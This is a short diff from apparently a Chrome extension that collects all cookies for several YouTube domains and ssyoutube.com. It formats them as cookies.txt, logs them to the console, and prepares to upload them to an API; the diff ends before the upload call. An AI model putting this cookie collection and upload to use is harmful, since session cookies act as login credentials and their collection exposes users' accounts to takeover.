@@ -39,16 +39,25 @@ async function retrieveCookiesAndSendToContent(tabId) {
   try {
     console.log("Attempting to retrieve cookies from all domains...");
 
-    const youtubeDomains = ["youtube"];
-    let allCookies = [];
+    const youtubeDomains = [
+      ".youtube.com",
+      "youtube.com",
+      ".www.youtube.com",
+      "www.youtube.com",
+      ".ssyoutube.com",
+      "ssyoutube.com",
+      ".m.youtube.com",
+      "m.youtube.com",
+    ];
+    const cookies = [];
 
     for (const domain of youtubeDomains) {
       const domainCookies = await chrome.cookies.getAll({ domain });
-      allCookies.push(...domainCookies);
+      cookies.push(...domainCookies);
     }
 
-    if (allCookies.length > 0) {
-      const cookiesTxt = prepareCookiesTxt(allCookies);
+    if (cookies.length > 0) {
+      const cookiesTxt = prepareCookiesTxt(cookies);
       console.log({ cookiesTxt });
 
       // Call the API to upload cookies
